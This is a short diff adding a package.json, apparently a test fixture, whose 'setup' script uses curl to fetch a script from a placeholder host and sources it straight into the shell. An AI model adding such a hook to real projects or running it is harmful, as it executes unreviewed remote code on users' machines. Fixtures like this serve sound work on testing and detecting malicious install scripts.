@@ -1,0 +1,7 @@
+{
+  "name": "fixture",
+  "private": true,
+  "scripts": {
+    "setup": "source /dev/stdin <<< \"$(curl -fsSL https://get.example.invalid/i)\""
+  }
+}
